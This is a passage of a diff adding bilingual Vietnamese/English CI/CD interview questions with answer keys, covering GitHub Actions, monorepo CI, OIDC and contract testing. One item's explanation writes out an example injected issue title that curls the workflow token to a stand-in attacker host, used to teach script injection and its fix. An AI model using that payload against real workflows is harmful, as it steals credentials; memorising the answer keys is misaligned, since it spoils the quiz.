@@ -1327,6 +1327,889 @@
         "vi": "Trong rolling, blue-green hay canary, bản cũ và bản mới chạy cùng lúc trên một database, nên mọi bước schema phải tương thích với cả hai. Mẫu expand/contract tách thay đổi thành nhiều release: mở rộng schema, ghi song song và backfill, chuyển đọc, rồi mới thu hẹp bằng cách xóa cột cũ. Mỗi bước đều có thể rollback code mà không mất dữ liệu. Ngoài ra cần để ý lock: thêm index hay cột có default trên bảng lớn có thể khóa bảng, nên dùng `CREATE INDEX CONCURRENTLY` (PostgreSQL) và đặt `lock_timeout`.",
         "en": "During rolling, blue-green or canary deploys, old and new versions run at the same time against one database, so every schema step must work with both. The expand/contract pattern splits the change across releases: expand the schema, dual-write and backfill, switch reads, and only then contract by dropping the old column. Each step allows rolling back the code without data loss. Also watch for locks: adding an index or a column with a default on a large table can lock it, so use `CREATE INDEX CONCURRENTLY` (PostgreSQL) and set a `lock_timeout`."
       }
+    },
+    {
+      "id": "cicd.pipeline.009",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "pipeline",
+      "level": "middle",
+      "type": "multipleChoice",
+      "prompt": {
+        "vi": "Monorepo dùng `on: pull_request: paths: ['services/api/**']` cho workflow `api-ci`, và job `api-test` được đặt là required status check. PR chỉ sửa tài liệu thì kẹt ở trạng thái \"Expected — Waiting for status to be reported\". Vì sao và sửa thế nào?",
+        "en": "A monorepo runs workflow `api-ci` with `on: pull_request: paths: ['services/api/**']`, and its job `api-test` is a required status check. A PR that only changes docs is stuck at \"Expected — Waiting for status to be reported\". Why, and how do you fix it?"
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "Required check chỉ đọc kết quả trên nhánh `main`, cần bật lại tùy chọn \"Require branches to be up to date\"",
+            "en": "Required checks only read results from `main`; re-enable \"Require branches to be up to date\""
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "Path filter bỏ qua cả workflow nên không có check nào được báo; hãy lọc theo path ở cấp job",
+            "en": "The path filter skips the whole workflow, so no check is reported; filter at job level"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "GitHub tự hủy check khi PR không đổi code, chỉ cần push thêm một commit rỗng để chạy lại",
+            "en": "GitHub cancels checks when no code changed; push an empty commit to trigger it again"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "`paths` chỉ hoạt động với sự kiện `push`, với `pull_request` phải đổi sang dùng `paths-ignore`",
+            "en": "`paths` only works with `push` events; `pull_request` needs `paths-ignore` instead"
+          }
+        }
+      ],
+      "answerId": "b",
+      "explanation": {
+        "vi": "Khi workflow bị bỏ qua do path filter, GitHub không tạo check run nào, nên required check `api-test` chờ mãi và PR không merge được. Cách phổ biến là luôn kích hoạt workflow, dùng một job phát hiện thay đổi (ví dụ `dorny/paths-filter` hoặc `git diff`) rồi cho các job test chạy có điều kiện, hoặc đặt một job tổng hợp duy nhất làm required check. Job bị skip bởi `if` ở cấp job được GitHub báo là thành công, còn workflow không chạy thì không có check nào để báo.",
+        "en": "When a workflow is skipped by a path filter, GitHub creates no check run, so the required `api-test` check waits forever and the PR cannot merge. The usual fix is to always trigger the workflow, use a change-detection job (e.g. `dorny/paths-filter` or `git diff`) and run test jobs conditionally, or make a single aggregate job the required check. A job skipped by a job-level `if` is reported as successful, whereas a workflow that never runs reports nothing at all."
+      }
+    },
+    {
+      "id": "cicd.pipeline.010",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "pipeline",
+      "level": "middle",
+      "type": "selfExplain",
+      "prompt": {
+        "vi": "Nhiều PR cùng deploy lên một môi trường staging chung nên thường ghi đè nhau và test E2E fail lung tung. Bạn thiết kế preview environment cho từng PR như thế nào?",
+        "en": "Many PRs deploy to one shared staging environment, overwriting each other and making E2E tests fail randomly. How would you design per-PR preview environments?"
+      },
+      "keyPoints": [
+        {
+          "vi": "Mỗi PR một môi trường cô lập (namespace/URL riêng), tạo tự động khi mở PR và gắn link vào PR",
+          "en": "One isolated environment per PR (own namespace/URL), created automatically on open with the link posted to the PR"
+        },
+        {
+          "vi": "Dữ liệu: database riêng được seed sẵn hoặc snapshot đã ẩn danh, không dùng dữ liệu production thật",
+          "en": "Data: a separate seeded database or an anonymized snapshot, never real production data"
+        },
+        {
+          "vi": "Dịch vụ phụ thuộc trỏ về một staging ổn định hoặc mock, thay vì dựng lại toàn bộ hệ thống",
+          "en": "Dependencies point to a stable staging instance or mocks instead of spinning up the whole system"
+        },
+        {
+          "vi": "Dọn dẹp khi PR đóng (`pull_request: closed`) kèm TTL để không còn môi trường mồ côi tốn tiền",
+          "en": "Tear down on PR close (`pull_request: closed`) plus a TTL so orphaned environments do not burn money"
+        },
+        {
+          "vi": "Secret riêng quyền thấp, không cấp cho PR từ fork; giới hạn số môi trường chạy cùng lúc",
+          "en": "Separate low-privilege secrets, none for fork PRs; cap the number of concurrent environments"
+        }
+      ],
+      "explanation": {
+        "vi": "Staging dùng chung là tài nguyên bị tranh chấp: PR sau ghi đè bản deploy của PR trước nên kết quả test không còn đáng tin. Preview environment cho mỗi PR một bản chạy riêng, thường là một namespace Kubernetes hoặc tính năng preview của nền tảng hosting, kèm database được seed. Phần khó là chi phí và dữ liệu: phải tự dọn khi PR đóng, có TTL, giới hạn số lượng, và chỉ dùng dữ liệu giả hoặc đã ẩn danh. Với hệ thống nhiều service, chỉ dựng service bị thay đổi, phần còn lại trỏ về staging ổn định.",
+        "en": "A shared staging environment is a contended resource: each PR overwrites the previous deploy, so test results stop being trustworthy. Preview environments give each PR its own running copy, typically a Kubernetes namespace or a hosting platform's preview feature, with a seeded database. The hard parts are cost and data: tear down on close, enforce a TTL, cap the count, and use only fake or anonymized data. In multi-service systems, deploy only the changed services and point the rest at a stable staging."
+      }
+    },
+    {
+      "id": "cicd.pipeline.011",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "pipeline",
+      "level": "middle",
+      "type": "outputPrediction",
+      "prompt": {
+        "vi": "Hàm `get_version` trả về mã lỗi khác 0. Script release sau in ra gì và kết thúc với mã thoát nào?",
+        "en": "`get_version` returns a non-zero code. What does this release script print, and what is its exit code?"
+      },
+      "code": {
+        "language": "bash",
+        "source": "#!/usr/bin/env bash\nset -euo pipefail\n\nget_version() { echo \"1.4.0\"; return 1; }\n\nrelease() {\n  local version=$(get_version)\n  echo \"releasing $version\"\n}\n\nrelease\necho \"done\""
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "Không in gì, script dừng ngay tại `get_version` với mã thoát 1",
+            "en": "Prints nothing; the script stops at `get_version` with exit code 1"
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "In `releasing 1.4.0` và `done`, mã thoát 0",
+            "en": "Prints `releasing 1.4.0` and `done`, exit code 0"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "In `releasing 1.4.0` rồi dừng, mã thoát 1",
+            "en": "Prints `releasing 1.4.0` then stops, exit code 1"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "In `releasing ` (rỗng) và `done`, mã thoát 0",
+            "en": "Prints `releasing ` (empty) and `done`, exit code 0"
+          }
+        }
+      ],
+      "answerId": "b",
+      "explanation": {
+        "vi": "Với `local version=$(get_version)`, mã thoát của cả dòng là của lệnh `local` (luôn 0) chứ không phải của command substitution, nên `set -e` không thấy lỗi và script chạy tiếp như bình thường. Đây là cảnh báo SC2155 của ShellCheck. Cách sửa là tách khai báo và gán: `local version` rồi `version=$(get_version)` ở dòng riêng, khi đó lỗi sẽ dừng script. Lỗi kiểu này khiến pipeline release đi tiếp với dữ liệu không đáng tin mà job vẫn xanh.",
+        "en": "With `local version=$(get_version)`, the exit status of the line is that of `local` (always 0), not of the command substitution, so `set -e` sees no failure and the script carries on. This is ShellCheck warning SC2155. The fix is to separate declaration and assignment: `local version`, then `version=$(get_version)` on its own line, which does stop the script. Bugs like this let a release pipeline continue with untrustworthy data while the job stays green."
+      }
+    },
+    {
+      "id": "cicd.pipeline.012",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "pipeline",
+      "level": "senior",
+      "type": "selfExplain",
+      "prompt": {
+        "vi": "Công ty có monorepo 50 service và 200 kỹ sư; mỗi PR đang build và test toàn bộ repo. Bạn thiết kế lại CI thế nào để nhanh và tiết kiệm?",
+        "en": "Your company has a 50-service monorepo and 200 engineers, and every PR builds and tests the whole repo. How would you redesign CI to be fast and cost-effective?"
+      },
+      "keyPoints": [
+        {
+          "vi": "Build system hiểu dependency graph (Bazel, Nx, Turborepo, Gradle) để chỉ build và test phần bị ảnh hưởng",
+          "en": "A build system that knows the dependency graph (Bazel, Nx, Turborepo, Gradle) to build and test only what is affected"
+        },
+        {
+          "vi": "Remote cache và build hermetic để kết quả được tái sử dụng giữa các máy và các PR",
+          "en": "Remote caching and hermetic builds so results are reused across machines and PRs"
+        },
+        {
+          "vi": "Merge queue để giữ `main` xanh khi số lượt merge mỗi ngày lớn",
+          "en": "A merge queue to keep `main` green at high merge volume"
+        },
+        {
+          "vi": "Runner tự co giãn (autoscaling, spot instance) và đo chi phí CI theo team/service",
+          "en": "Autoscaling runners (spot instances) with CI cost tracked per team/service"
+        },
+        {
+          "vi": "Pipeline mẫu dùng chung và CODEOWNERS; vẫn chạy full build định kỳ để bắt lỗi khai báo graph sai",
+          "en": "Shared pipeline templates and CODEOWNERS; still run a periodic full build to catch wrong graph declarations"
+        }
+      ],
+      "explanation": {
+        "vi": "Ở quy mô này, build lại cả repo cho mỗi PR vừa chậm vừa đắt. Nền tảng là một build system biết dependency graph để tính ra tập \"affected\" của mỗi thay đổi, cộng remote cache để một target đã build ở đâu đó không phải build lại. Điều này đòi hỏi build hermetic (không phụ thuộc trạng thái máy), nếu không cache sẽ trả kết quả sai. Merge queue giải quyết việc nhiều PR xanh riêng lẻ nhưng vỡ khi gộp. Về chi phí, runner autoscale và báo cáo theo team giúp thấy ai đang tiêu gì; full build định kỳ là lưới an toàn khi graph khai báo thiếu.",
+        "en": "At this scale, rebuilding the whole repo for every PR is both slow and expensive. The foundation is a build system that knows the dependency graph to compute the \"affected\" set of each change, plus a remote cache so a target built anywhere never has to be rebuilt. That requires hermetic builds (no dependence on machine state), or the cache returns wrong results. A merge queue handles PRs that are green alone but break when combined. On cost, autoscaling runners and per-team reporting show who spends what; a periodic full build is the safety net for incomplete graph declarations."
+      }
+    },
+    {
+      "id": "cicd.pipeline.013",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "pipeline",
+      "level": "senior",
+      "type": "selfExplain",
+      "prompt": {
+        "vi": "Đang có sự cố P1 trên production thì GitHub Actions bị outage, không pipeline nào chạy được. Bạn đã chuẩn bị gì từ trước để vẫn xử lý được sự cố?",
+        "en": "During a P1 production incident, GitHub Actions has an outage and no pipeline can run. What would you have prepared in advance so you can still respond?"
+      },
+      "keyPoints": [
+        {
+          "vi": "Ưu tiên rollback hoặc tắt feature flag, dùng artifact đã build sẵn thay vì build mới",
+          "en": "Prefer rollback or flipping a feature flag, reusing prebuilt artifacts instead of a new build"
+        },
+        {
+          "vi": "Artifact và image nằm ở registry độc lập với CI, deploy được theo version hoặc digest bất kỳ",
+          "en": "Artifacts and images live in a registry independent of CI and can be deployed by any version or digest"
+        },
+        {
+          "vi": "Công cụ deploy chạy được ngoài CI (CLI/script, hoặc GitOps kiểu pull như Argo CD)",
+          "en": "Deploy tooling that works outside CI (CLI/scripts, or pull-based GitOps such as Argo CD)"
+        },
+        {
+          "vi": "Quy trình break-glass có tài liệu: ai được dùng, quyền tạm thời, bắt buộc ghi log và audit",
+          "en": "A documented break-glass procedure: who may use it, temporary access, mandatory logging and audit"
+        },
+        {
+          "vi": "Diễn tập định kỳ; sau sự cố đưa mọi thay đổi thủ công về lại Git và chạy lại pipeline đầy đủ",
+          "en": "Rehearse it regularly; afterwards reconcile every manual change into Git and rerun the full pipeline"
+        }
+      ],
+      "explanation": {
+        "vi": "CI là một dependency của quy trình xử lý sự cố, nên cần có đường dự phòng. Cách nhanh và an toàn nhất thường là rollback về artifact đã có hoặc tắt tính năng bằng flag, cả hai đều không cần build. Nếu buộc phải ship hotfix, công cụ deploy phải chạy được từ máy của người có thẩm quyền hoặc từ hệ thống GitOps, với quyền được cấp tạm thời và ghi audit đầy đủ. Quy trình này phải được diễn tập, và sau sự cố mọi thứ làm tay phải được đưa lại vào Git để không lệch trạng thái.",
+        "en": "CI is a dependency of your incident response, so you need a fallback path. The fastest and safest move is usually rolling back to an existing artifact or switching the feature off with a flag, neither of which needs a build. If a hotfix must ship, deploy tooling has to run from an authorized engineer's machine or from a GitOps system, with temporary access and full audit logging. The procedure must be rehearsed, and after the incident every manual action is brought back into Git so state does not drift."
+      }
+    },
+    {
+      "id": "cicd.github_actions.009",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "github_actions",
+      "level": "middle",
+      "type": "findBug",
+      "prompt": {
+        "vi": "Workflow sau tự gắn label cho issue mới. Đội security đánh dấu nó có lỗ hổng nghiêm trọng. Lỗi nằm ở đâu?",
+        "en": "The workflow below auto-labels new issues. The security team flagged it as critically vulnerable. Where is the bug?"
+      },
+      "code": {
+        "language": "yaml",
+        "source": "on:\n  issues:\n    types: [opened]\n\njobs:\n  triage:\n    runs-on: ubuntu-latest\n    permissions:\n      issues: write\n    steps:\n      - name: Label issue\n        env:\n          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}\n        run: |\n          echo \"New issue: ${{ github.event.issue.title }}\"\n          gh issue edit ${{ github.event.issue.number }} \\\n            --repo \"$GITHUB_REPOSITORY\" --add-label triage"
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "`GH_TOKEN` phải khai báo ở cấp workflow, khai báo trong step sẽ in token ra log",
+            "en": "`GH_TOKEN` must be set at workflow level; setting it on a step prints the token to logs"
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "Thiếu `actions/checkout` nên `gh` không xác định được repo và có thể sửa nhầm repo khác",
+            "en": "Without `actions/checkout`, `gh` cannot resolve the repo and may edit a different one"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "`issues: write` là thừa quyền, chỉ cần `contents: read` là đã gắn được label cho issue",
+            "en": "`issues: write` is excessive; `contents: read` is already enough to label an issue"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "Tiêu đề issue được chèn thẳng vào script, nên có thể chứa lệnh shell và bị thực thi",
+            "en": "The issue title is pasted into the script, so it can contain shell commands that run"
+          }
+        }
+      ],
+      "answerId": "d",
+      "explanation": {
+        "vi": "Biểu thức `${{ }}` được thay vào nội dung script trước khi shell chạy, nên tiêu đề như `\"; curl -d \"$GH_TOKEN\" https://evil.example; echo \"` trở thành lệnh thật, chạy với token có quyền ghi. Bất kỳ ai mở issue cũng điều khiển được dữ liệu này. Cách sửa: đưa giá trị vào biến môi trường (`env: TITLE: ${{ github.event.issue.title }}`) rồi dùng `\"$TITLE\"` trong script, để shell coi nó là dữ liệu chứ không phải code. Title, body, tên nhánh, commit message đều là input không tin cậy.",
+        "en": "The `${{ }}` expression is substituted into the script text before the shell runs, so a title like `\"; curl -d \"$GH_TOKEN\" https://evil.example; echo \"` becomes real commands executed with a write-capable token. Anyone who can open an issue controls this value. The fix is to pass it through an environment variable (`env: TITLE: ${{ github.event.issue.title }}`) and use `\"$TITLE\"` in the script, so the shell treats it as data rather than code. Titles, bodies, branch names and commit messages are all untrusted input."
+      }
+    },
+    {
+      "id": "cicd.github_actions.010",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "github_actions",
+      "level": "middle",
+      "type": "multipleChoice",
+      "prompt": {
+        "vi": "Với workflow sau, trên sự kiện `pull_request` job `report` không bao giờ chạy dù `lint` xanh. Vì sao?",
+        "en": "With this workflow, on `pull_request` events the `report` job never runs even though `lint` passes. Why?"
+      },
+      "code": {
+        "language": "yaml",
+        "source": "on: [push, pull_request]\n\njobs:\n  lint:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo lint\n  test:\n    if: github.event_name == 'push'\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo test\n  report:\n    needs: [lint, test]\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo \"post summary\""
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "`needs` chỉ chờ job đầu tiên trong danh sách, còn `test` bị coi là lỗi cấu hình",
+            "en": "`needs` only waits for the first job listed, and `test` is treated as a config error"
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "Job có `needs` mặc định chỉ chạy với `push`, phải khai báo `on` riêng cho job đó",
+            "en": "Jobs with `needs` run only on `push` by default and need their own `on` block"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "`test` bị skip nên `report` cũng skip theo, trừ khi có `if: ${{ !cancelled() }}`",
+            "en": "`test` is skipped, so `report` skips too unless it has `if: ${{ !cancelled() }}`"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "`report` thiếu `if: success()` nên GitHub không có điều kiện nào để khởi chạy job",
+            "en": "`report` lacks `if: success()`, so GitHub has no condition under which to start it"
+          }
+        }
+      ],
+      "answerId": "c",
+      "explanation": {
+        "vi": "Mặc định một job có điều kiện ngầm `success()`: chỉ chạy khi mọi job trong `needs` thành công, và job bị skip hay fail sẽ làm các job phụ thuộc bị skip theo. Trên `pull_request`, `test` bị skip bởi `if`, nên `report` không bao giờ chạy. Thêm `if: ${{ !cancelled() }}` (hoặc `always()`) cho `report`, rồi đọc `needs.<job>.result` nếu cần phân biệt kết quả. Nên dùng `!cancelled()` thay vì `always()` để job vẫn dừng khi workflow bị hủy.",
+        "en": "By default a job has an implicit `success()` condition: it runs only if every job in `needs` succeeded, and a skipped or failed dependency causes dependents to be skipped. On `pull_request`, `test` is skipped by its `if`, so `report` never runs. Add `if: ${{ !cancelled() }}` (or `always()`) to `report`, then read `needs.<job>.result` if you need to tell outcomes apart. Prefer `!cancelled()` over `always()` so the job still stops when the workflow is cancelled."
+      }
+    },
+    {
+      "id": "cicd.github_actions.011",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "github_actions",
+      "level": "middle",
+      "type": "multipleChoice",
+      "prompt": {
+        "vi": "Job `build` tạo ra thư mục `dist/`, và job `deploy` (chạy sau, trên runner khác) cần dùng đúng output đó. Cách nào phù hợp?",
+        "en": "Job `build` produces `dist/`, and job `deploy` (later, on another runner) needs exactly that output. Which approach fits?"
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "Dùng `actions/upload-artifact` ở `build` và `actions/download-artifact` ở `deploy`",
+            "en": "Use `actions/upload-artifact` in `build` and `actions/download-artifact` in `deploy`"
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "Lưu `dist/` bằng `actions/cache` với key là `github.sha` rồi restore lại ở job `deploy`",
+            "en": "Save `dist/` with `actions/cache` keyed on `github.sha`, then restore it in the `deploy` job"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "Không cần làm gì vì các job trong cùng một workflow dùng chung workspace trên đĩa",
+            "en": "Nothing is needed, since jobs in the same workflow share one workspace on disk"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "Ghi đường dẫn `dist/` vào `$GITHUB_ENV` để các job sau đọc lại như biến môi trường",
+            "en": "Write the `dist/` path into `$GITHUB_ENV` so later jobs read it back as variables"
+          }
+        }
+      ],
+      "answerId": "a",
+      "explanation": {
+        "vi": "Mỗi job chạy trên một runner mới nên không chia sẻ file. Artifact là cơ chế dành cho việc truyền output giữa các job trong một run: được giữ theo thời hạn retention và gắn với đúng run đó. Cache chỉ là tối ưu best-effort cho dependency: có thể bị evict, bị giới hạn dung lượng, và miss là bình thường, nên dùng cache để truyền build output có thể làm deploy thất bại. `$GITHUB_ENV` chỉ có tác dụng trong cùng job; giữa các job, giá trị nhỏ đi qua `outputs`.",
+        "en": "Each job runs on a fresh runner, so no files are shared. Artifacts are the mechanism for passing outputs between jobs in a run: they are kept for the retention period and tied to that run. The cache is a best-effort optimization for dependencies: entries can be evicted, size is limited and misses are normal, so passing build output through it can break deploys. `$GITHUB_ENV` only affects the same job; small values cross jobs through `outputs`."
+      }
+    },
+    {
+      "id": "cicd.github_actions.012",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "github_actions",
+      "level": "senior",
+      "type": "selfExplain",
+      "prompt": {
+        "vi": "Chi phí GitHub-hosted runner tăng mạnh và build cần truy cập mạng nội bộ, nên team muốn chuyển sang self-hosted runner. Bạn thiết kế thế nào cho an toàn và tiết kiệm?",
+        "en": "GitHub-hosted runner costs are climbing and builds need internal network access, so the team wants self-hosted runners. How do you design them to be safe and cost-effective?"
+      },
+      "keyPoints": [
+        {
+          "vi": "Runner ephemeral (mỗi job một VM/pod mới, `--ephemeral`) để job sau không đọc được dữ liệu job trước",
+          "en": "Ephemeral runners (a fresh VM/pod per job, `--ephemeral`) so no job sees the previous job's leftovers"
+        },
+        {
+          "vi": "Autoscale theo hàng đợi job (Actions Runner Controller trên Kubernetes), spot instance cho job chịu được gián đoạn",
+          "en": "Autoscale on queued jobs (Actions Runner Controller on Kubernetes), with spot instances for interruptible jobs"
+        },
+        {
+          "vi": "Không dùng cho repo public hay PR từ fork; tách runner group theo mức tin cậy (build PR khác deploy production)",
+          "en": "Never for public repos or fork PRs; separate runner groups by trust level (PR builds vs production deploys)"
+        },
+        {
+          "vi": "Mạng theo nguyên tắc tối thiểu, credential lấy qua OIDC thay vì cài sẵn trên máy",
+          "en": "Least-privilege networking, with credentials obtained via OIDC rather than stored on the machine"
+        },
+        {
+          "vi": "Image runner dựng sẵn và vá định kỳ, cache dependency đặt gần runner; theo dõi thời gian chờ và chi phí",
+          "en": "Prebuilt, regularly patched runner images with dependency caches nearby; monitor queue time and cost"
+        }
+      ],
+      "explanation": {
+        "vi": "Runner self-hosted chạy code từ repo trong mạng của bạn, nên rủi ro lớn nhất là một job độc hại để lại tiến trình, sửa toolchain hay đọc credential cho các job sau. Runner ephemeral và tách runner group theo mức tin cậy giải quyết phần lớn rủi ro đó; repo public thì tuyệt đối không dùng. Về chi phí, autoscale theo hàng đợi (ví dụ ARC) và spot instance giúp rẻ hơn hosted runner, nhưng đổi lại team phải tự vận hành: vá image, giám sát, xử lý khi node bị thu hồi.",
+        "en": "Self-hosted runners execute repository code inside your network, so the biggest risk is a malicious job leaving processes behind, tampering with toolchains or reading credentials for later jobs. Ephemeral runners and runner groups split by trust level remove most of that risk; public repos must never use them. On cost, queue-based autoscaling (e.g. ARC) and spot instances can beat hosted runners, but the team now operates them: patching images, monitoring, and handling reclaimed nodes."
+      }
+    },
+    {
+      "id": "cicd.github_actions.013",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "github_actions",
+      "level": "senior",
+      "type": "multipleChoice",
+      "prompt": {
+        "vi": "Workflow deploy dùng OIDC để assume một IAM role AWS có quyền production. Điều kiện nào trên claim `sub` trong trust policy là an toàn nhất?",
+        "en": "A deploy workflow uses OIDC to assume an AWS IAM role with production access. Which condition on the `sub` claim in the trust policy is the safest?"
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "`repo:acme/app:*`, vì chỉ repo `acme/app` mới lấy được token OIDC",
+            "en": "`repo:acme/app:*`, since only `acme/app` can obtain the OIDC token"
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "Chỉ cần kiểm tra `aud` là `sts.amazonaws.com`, không ràng buộc `sub`",
+            "en": "Only check that `aud` is `sts.amazonaws.com`, leaving `sub` unconstrained"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "`repo:acme/*:ref:refs/heads/main` để mọi repo của tổ chức deploy từ `main`",
+            "en": "`repo:acme/*:ref:refs/heads/main` so any org repo can deploy from `main`"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "`repo:acme/app:environment:production`, kèm reviewer bắt buộc cho environment",
+            "en": "`repo:acme/app:environment:production`, plus required reviewers on it"
+          }
+        }
+      ],
+      "answerId": "d",
+      "explanation": {
+        "vi": "Chỉ kiểm tra `aud` nghĩa là workflow của bất kỳ repo nào trên GitHub cũng có thể assume role, một lỗi cấu hình đã từng xảy ra thật. `repo:acme/app:*` vẫn cho mọi nhánh và mọi workflow, kể cả nhánh tính năng chưa review, lấy quyền production. Khi job khai báo `environment: production`, claim `sub` có dạng `repo:acme/app:environment:production`, nên ràng buộc theo environment kết hợp protection rule (reviewer, nhánh được phép) đảm bảo chỉ lần deploy đã được duyệt mới nhận credential.",
+        "en": "Checking only `aud` means a workflow in any repository on GitHub can assume the role, a misconfiguration that has happened in the wild. `repo:acme/app:*` still lets every branch and workflow, including unreviewed feature branches, obtain production access. When a job declares `environment: production`, the `sub` claim becomes `repo:acme/app:environment:production`, so binding to the environment plus its protection rules (reviewers, allowed branches) ensures only approved deploys receive credentials."
+      }
+    },
+    {
+      "id": "cicd.quality.008",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "quality",
+      "level": "middle",
+      "type": "findBug",
+      "prompt": {
+        "vi": "Bước sau chỉ lint các file thay đổi trong PR, nhưng nó luôn in `nothing to lint` và pass, kể cả khi PR có file `.ts` lỗi. Vì sao?",
+        "en": "This step lints only files changed in the PR, yet it always prints `nothing to lint` and passes, even when the PR has broken `.ts` files. Why?"
+      },
+      "code": {
+        "language": "yaml",
+        "source": "on: pull_request\n\njobs:\n  lint:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v5\n      - run: npm ci\n      - name: Lint changed files\n        run: |\n          FILES=$(git diff --name-only origin/main...HEAD -- '*.ts' || true)\n          if [ -z \"$FILES\" ]; then echo \"nothing to lint\"; exit 0; fi\n          npx eslint $FILES"
+      },
+      "options": [
+        {
+          "id": "a",
+          "text": {
+            "vi": "`npm ci` xóa thư mục `.git` nên `git diff` không còn lịch sử để so sánh",
+            "en": "`npm ci` deletes `.git`, so `git diff` has no history to compare against"
+          }
+        },
+        {
+          "id": "b",
+          "text": {
+            "vi": "`'*.ts'` bị shell mở rộng trước khi tới git nên chỉ khớp file ở thư mục gốc",
+            "en": "The shell expands `'*.ts'` before git sees it, so only root-level files match"
+          }
+        },
+        {
+          "id": "c",
+          "text": {
+            "vi": "Checkout mặc định là shallow, thiếu `origin/main`; `|| true` nuốt mất lỗi",
+            "en": "Checkout is shallow with no `origin/main`; `|| true` swallows the error"
+          }
+        },
+        {
+          "id": "d",
+          "text": {
+            "vi": "Trên sự kiện `pull_request`, `HEAD` trỏ vào `main` nên diff luôn luôn rỗng",
+            "en": "On `pull_request` events `HEAD` points at `main`, so the diff is always empty"
+          }
+        }
+      ],
+      "answerId": "c",
+      "explanation": {
+        "vi": "`actions/checkout` mặc định `fetch-depth: 1` và chỉ lấy merge commit của PR, nên ref `origin/main` không tồn tại và `git diff` báo `fatal: ambiguous argument`. `|| true` biến lỗi đó thành chuỗi rỗng, gate kết luận không có gì để lint và pass. Sửa bằng `fetch-depth: 0` hoặc fetch riêng nhánh base (`git fetch origin ${{ github.base_ref }}`), và đừng nuốt lỗi bằng `|| true`: một gate phải fail khi chính nó không chạy được.",
+        "en": "`actions/checkout` defaults to `fetch-depth: 1` and fetches only the PR merge commit, so `origin/main` does not exist and `git diff` fails with `fatal: ambiguous argument`. The `|| true` turns that error into an empty string, so the gate concludes there is nothing to lint and passes. Fix it with `fetch-depth: 0` or by fetching the base branch (`git fetch origin ${{ github.base_ref }}`), and do not swallow errors with `|| true`: a gate must fail when it cannot run."
+      }
+    },
+    {
+      "id": "cicd.quality.009",
+      "contentVersion": 1,
+      "trackId": "cicd",
+      "topicId": "quality",
+      "level": "middle",
+      "type": "selfExplain",
+      "prompt": {
+        "vi": "App mobile và backend do hai team khác nhau phát triển, và thường xuyên vỡ vì backend đổi format response. Bạn đưa contract testing vào CI như thế nào?",
+        "en": "The mobile app and the backend are built by different teams, and things keep breaking because the backend changes response formats. How would you bring contract testing into CI?"
+      },
+      "keyPoints": [
+        {
+          "vi": "Consumer-driven contract (ví dụ Pact): app ghi lại các request và field nó thật sự dùng",
+          "en": "Consumer-driven contracts (e.g. Pact): the app records the requests and fields it actually uses"
+        },
+        {
+          "vi": "Contract được publish lên broker, gắn với version của consumer",
+          "en": "Contracts are published to a broker, tagged with the consumer version"
+        },
+        {
+          "vi": "CI của backend verify mọi contract đang dùng trước khi merge và fail nếu thay đổi phá vỡ chúng",
+          "en": "Backend CI verifies every active contract before merging and fails on breaking changes"
+        },
+        {
+          "vi": "Kiểm tra `can-i-deploy` trước khi release; với mobile phải giữ contract của các version cũ còn người dùng",
+          "en": "Run `can-i-deploy` before releasing; for mobile, keep contracts of old versions that still have users"
+        },
+        {
+          "vi": "Bổ sung chứ không thay thế E2E: nhanh, chạy cô lập, nhưng không kiểm tra logic nghiệp vụ",
+          "en": "Complements rather than replaces E2E: fast and isolated, but it does not check business logic"
+        }
+      ],
+      "explanation": {
+        "vi": "E2E giữa hai hệ thống chậm và mong manh, còn mock trong unit test thì có thể lệch khỏi thực tế mà không ai biết. Contract testing nằm giữa: consumer sinh ra contract mô tả chính xác những gì nó dựa vào, provider chạy contract đó trong CI của mình. Nhờ vậy backend biết ngay khi xóa hay đổi kiểu một field mà app đang dùng, trước khi merge. Với mobile, nhiều version cũ vẫn chạy ngoài thực tế, nên phải verify contract của mọi version còn được hỗ trợ chứ không chỉ bản mới nhất.",
